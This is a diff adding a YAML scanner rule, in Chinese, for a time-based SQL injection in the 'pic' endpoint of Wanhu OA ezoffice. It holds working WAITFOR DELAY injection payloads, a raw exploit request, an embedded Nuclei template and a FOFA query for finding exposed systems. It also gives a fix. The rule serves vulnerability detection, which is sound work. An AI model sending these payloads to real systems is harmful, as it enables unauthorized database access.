@@ -1,0 +1,93 @@
+Id:
+VulnIde: 'vuln-Tss-0482-3'
+Name: '万户OA-SQl注入-pic'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/defaultroot/platform/portal/portlet/pic/pic.jsp?num=1&channelId=1'';1--'
+    Remark: '第一步（基线）：把延时/重负载表达式换成常量 1 的同一请求，实测正常耗时'
+  - Method: GET
+    Url: '/defaultroot/platform/portal/portlet/pic/pic.jsp?num=1&channelId=1'';WAITFOR%20DELAY%20%270:0:5%27--'
+    Remark: '第二步（注入）：原始载荷（含延时/重负载表达式），耗时显著长于基线即判定'
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ''
+    BaselineIndex: 0
+    DeltaMs: 6000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 55
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.1'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 产品简介
+
+  万户OA ezoffice是万户网络协同办公产品多年来一直将主要精力致力于中高端市场的一款OA协同办公软件产品，统一的基础管理平台，实现用户数据统一管理、权限统一分配、身份统一认证。统一规划门户网站群和协同办公平台，将外网信息维护、客户服务、互动交流和日常工作紧密结合起来，有效提高工作效率。
+
+
+
+
+
+  
+
+  0x02 漏洞概述
+
+  万户OA pic 接口存在sql注入漏洞，攻击者可以通过构造恶意的SQL语句，成功注入并执行恶意数据库操作，可能导致敏感信息泄露、数据库被篡改或其他严重后果。
+
+  0x03 网络测绘
+
+
+  body="/defaultroot/"
+
+  0x04 漏洞复现
+
+
+
+
+
+
+  GET /defaultroot/platform/portal/portlet/pic/pic.jsp?num=1&channelId=1';WAITFOR%20DELAY%20%270:0:5%27-- HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/99.0.4844.84 Safari/537.36
+
+  0x05 Nuclei
+
+
+  id: wanhu-pic-sqli
+
+  info:
+  name: 万户OA-SQl注入-pic
+  author: rain
+  severity: high
+  metadata:
+  fofa-query: body="/defaultroot/"
+
+  requests:
+  - raw:
+  - | 
+  GET /defaultroot/platform/portal/portlet/pic/pic.jsp?num=1&channelId=1';WAITFOR%20DELAY%20%270:0:0%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/99.0.4844.84 Safari/537.36
+  - | 
+  GET /defaultroot/platform/portal/portlet/pic/pic.jsp?num=1&channelId=1';WAITFOR%20DELAY%20%270:0:2%27-- HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
+  【判定依据（耗时基线）】第二步带延时 payload（`WAITFOR DELAY '0:0:5'`），耗时 ≥ 第一步基线耗时 + 6000ms 即判定。用同一次扫描里**未注入请求的实测耗时**作基线，自适应目标与网络（绝对阈值在慢网络必误报）。
+  【已知边界】目标侧缓存/限流/抖动会干扰；payload 的数据库方言需与目标一致。
+  【语料来源】xsssql（xsssql/aid-6332）
+Solution: |-
+  使用参数化查询/预编译语句；对输入做类型与白名单校验；数据库账户最小权限；对接口做频率限制与超时控制（降低重负载注入的影响）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
